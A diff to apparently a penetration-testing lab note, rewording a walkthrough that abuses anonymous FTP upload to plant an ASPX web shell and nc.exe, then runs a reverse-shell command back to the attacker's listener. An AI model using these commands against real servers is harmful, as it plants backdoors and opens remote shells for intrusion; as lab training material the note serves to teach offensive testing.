@@ -1,10 +1,11 @@
 ---
 icon: folder-open
+description: FTP file upload abuse with an ASPX web shell and nc.exe reverse shell.
 ---
 
-# FTP - Reverse shell and web shell attack
+# FTP - Reverse Shell and Web Shell Attack
 
-## **Exploitation - Reverse Shell via FTP**
+## **Reverse Shell via FTP Upload**
 
 ### **Upload an ASPX web shell**
 
@@ -15,7 +16,7 @@ locate cmd.aspx
 cp /usr/share/davtest/backdoors/aspx_cmd.aspx .
 ```
 
-Then we import it to the FTP server:
+Upload it to the FTP server:
 
 ```bash
 ftp 10.10.10.5
@@ -23,7 +24,7 @@ anonymous
 put aspx_cmd.aspx
 ```
 
-We access the web shell via the HTTP server and execute commands, for example:
+Access the web shell through the HTTP server and execute commands, for example:
 
 ```bash
 ipconfig
@@ -33,14 +34,14 @@ ipconfig
 
 ### **Upload the `nc.exe` binary for a reverse shell**
 
-We download **`nc.exe`** from SecLists:
+Download **`nc.exe`** from SecLists:
 
 ```bash
 locate nc.exe 
 cp /usr/share/SecLists/Web-Shells/FuzzDB/nc.exe .
 ```
 
-Then, we add it to the FTP server:
+Upload it to the FTP server:
 
 ```bash
 ftp 10.10.10.5
@@ -66,7 +67,7 @@ Set up an `nc` listener on port 443:
 rlwrap nc -nvlp 443
 ```
 
-From the target machine, we execute the following command via the web shell:
+From the target machine, execute the following command through the web shell:
 
 ```powershell
 C:\inetpub\wwwroot\nc.exe -e cmd 10.10.14.26 443
